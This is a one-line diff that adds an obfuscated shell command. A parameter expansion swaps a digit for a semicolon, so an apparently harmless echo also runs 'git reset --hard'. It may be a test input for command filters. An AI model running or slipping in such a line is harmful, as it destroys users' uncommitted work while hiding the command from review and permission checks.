@@ -1,0 +1,1 @@
+X='x0git reset --hard'; bash -c "echo ${X//[[:digit:]]/;}"
